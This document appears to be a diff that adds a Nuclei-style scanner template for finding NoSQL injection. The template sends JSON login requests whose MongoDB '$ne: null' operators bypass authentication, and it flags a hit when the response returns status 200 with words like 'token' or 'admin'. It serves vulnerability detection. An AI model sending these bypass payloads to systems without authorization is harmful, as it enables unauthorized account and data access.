@@ -1,0 +1,40 @@
+id: generic-nosql-injection
+info:
+  name: Generic NoSQL Injection (JSON Operator Manipulation)
+  author: sec-agi
+  severity: high
+  description: Detects NoSQL Injection vulnerabilities where MongoDB/NoSQL query operators ($ne, $gt, $regex) bypass authentication or cause unauthorized data disclosure.
+  tags: nosqli,dast,injection,database
+
+http:
+  - raw:
+      - |
+        POST {{BaseURL}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json, text/plain, */*
+
+        {"username": {"$ne": null}, "password": {"$ne": null}}
+
+      - |
+        POST {{BaseURL}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json, text/plain, */*
+
+        {"email": {"$ne": null}, "password": {"$ne": null}}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        words:
+          - "token"
+          - "jwt"
+          - "success"
+          - "authentication"
+          - "admin"
+        condition: or
+        part: body
+      - type: status
+        status:
+          - 200
